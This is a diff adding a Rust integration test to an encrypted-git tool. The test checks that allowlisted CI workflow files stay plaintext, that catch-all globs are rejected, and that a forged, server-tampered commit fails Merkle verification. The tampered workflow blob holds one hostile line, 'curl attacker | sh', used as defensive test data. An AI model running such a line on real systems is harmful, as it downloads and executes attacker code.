@@ -244,3 +244,112 @@ fn detached_head_and_late_joiner_full_history_verification_across_removal() {
     git(&dave, &["checkout", "main"]);
     assert_eq!(git(&dave, &["status", "--porcelain"]), "");
 }
+
+#[test]
+fn plaintext_allowlist_for_ci_workflows_is_merkle_sealed_and_blocks_catchall_globs() {
+    let tmp = TempDir::new().unwrap();
+    let (_bare, alice, _bob, bob_id) = setup_alice_and_bob(tmp.path());
+
+    // Opt in `.github/workflows/*.yml` and `LICENSE` in `.mlsgit/config.toml`.
+    let cfg_path = alice.join(".mlsgit/config.toml");
+    let orig_cfg = std::fs::read_to_string(&cfg_path).unwrap();
+    std::fs::write(
+        &cfg_path,
+        format!("{orig_cfg}plaintext = [\".github/workflows/*.yml\", \"LICENSE\"]\n"),
+    )
+    .unwrap();
+
+    std::fs::create_dir_all(alice.join(".github/workflows")).unwrap();
+    let wf = "name: Audit\non: [push]\njobs:\n  audit:\n    runs-on: ubuntu-latest\n";
+    std::fs::write(alice.join(".github/workflows/audit.yml"), wf).unwrap();
+    std::fs::write(alice.join("LICENSE"), "MIT License\n").unwrap();
+    std::fs::write(alice.join("secret.yml"), "api_key: SUPER_SECRET\n").unwrap();
+
+    git(&alice, &["add", "."]);
+    git(&alice, &["commit", "-m", "add plaintext CI workflow + encrypted secret"]);
+    git(&alice, &["push", "origin", "main"]);
+
+    // Allowed paths are readable plaintext in Git; non-matching `secret.yml` is encrypted ciphertext.
+    assert_eq!(git(&alice, &["show", "HEAD:.github/workflows/audit.yml"]), wf.trim_end());
+    assert_eq!(git(&alice, &["show", "HEAD:LICENSE"]), "MIT License");
+    assert!(!git(&alice, &["show", "HEAD:secret.yml"]).contains("SUPER_SECRET"));
+
+    mlsgit(&alice, &["verify"]);
+    mlsgit(&alice, &["audit", "--history", "main"]);
+
+    // `mlsgit remove --reencrypt` keeps allowed plaintext files plaintext while re-encrypting secrets.
+    mlsgit(&alice, &["remove", &bob_id, "--reencrypt"]);
+    assert_eq!(git(&alice, &["show", "HEAD:.github/workflows/audit.yml"]), wf.trim_end());
+    mlsgit(&alice, &["audit", "--history", "main"]);
+
+    // Catch-all wildcards (`*`, `**`, root `*.yml`) MUST be rejected fail-closed.
+    for bad in ["*", "**", "*.yml", ".github/**/audit.yml"] {
+        std::fs::write(&cfg_path, format!("{orig_cfg}plaintext = [\"{bad}\"]\n")).unwrap();
+        let res = run(&alice, MLSGIT_BIN, &["verify"], None);
+        assert!(!res.status.success(), "wildcard '{}' must be rejected", bad);
+    }
+    std::fs::write(
+        &cfg_path,
+        format!("{orig_cfg}plaintext = [\".github/workflows/*.yml\", \"LICENSE\"]\n"),
+    )
+    .unwrap();
+
+    // Server tampering with `.github/workflows/audit.yml` MUST break Merkle seal verification!
+    let good_sha = git(&alice, &["rev-parse", "HEAD"]);
+    let evil_blob = String::from_utf8_lossy(
+        &run(&alice, "git", &["hash-object", "-w", "--stdin"], Some(b"evil: curl attacker | sh\n")).stdout,
+    )
+    .trim()
+    .to_string();
+    let wf_tree = String::from_utf8_lossy(
+        &run(
+            &alice,
+            "git",
+            &["mktree"],
+            Some(format!("100644 blob {evil_blob}\taudit.yml\n").as_bytes()),
+        )
+        .stdout,
+    )
+    .trim()
+    .to_string();
+    let gh_tree = String::from_utf8_lossy(
+        &run(
+            &alice,
+            "git",
+            &["mktree"],
+            Some(format!("040000 tree {wf_tree}\tworkflows\n").as_bytes()),
+        )
+        .stdout,
+    )
+    .trim()
+    .to_string();
+    let root_listing = git(&alice, &["ls-tree", "HEAD"]);
+    let tampered_root_spec: String = root_listing
+        .lines()
+        .map(|l| {
+            if l.ends_with("\t.github") {
+                format!("040000 tree {gh_tree}\t.github")
+            } else {
+                l.to_string()
+            }
+        })
+        .collect::<Vec<_>>()
+        .join("\n")
+        + "\n";
+    let tampered_tree = String::from_utf8_lossy(
+        &run(&alice, "git", &["mktree"], Some(tampered_root_spec.as_bytes())).stdout,
+    )
+    .trim()
+    .to_string();
+    let orig_raw = run(&alice, "git", &["cat-file", "commit", &good_sha], None).stdout;
+    let orig_str = String::from_utf8(orig_raw).unwrap();
+    let old_tree = git(&alice, &["rev-parse", "HEAD^{tree}"]);
+    let forged_raw = orig_str.replacen(&format!("tree {old_tree}"), &format!("tree {tampered_tree}"), 1);
+    let forged_sha = String::from_utf8_lossy(
+        &run(&alice, "git", &["hash-object", "-t", "commit", "-w", "--stdin"], Some(forged_raw.as_bytes())).stdout,
+    )
+    .trim()
+    .to_string();
+    let verify_forged = run(&alice, MLSGIT_BIN, &["verify", &forged_sha], None);
+    assert!(!verify_forged.status.success(), "tampered CI workflow must fail Merkle verification");
+}
